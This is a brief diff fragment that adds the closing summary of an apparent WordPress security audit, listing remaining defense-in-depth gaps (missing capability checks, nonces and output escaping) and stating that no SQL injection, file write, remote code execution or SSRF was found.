+The remaining findings are defense-in-depth gaps (missing capability checks, missing nonces, missing output escaping) that individually have lower exploitability but collectively weaken the security posture.
+
+No SQL injection, no arbitrary file write, no remote code execution, and no direct WordPress SSRF were identified.
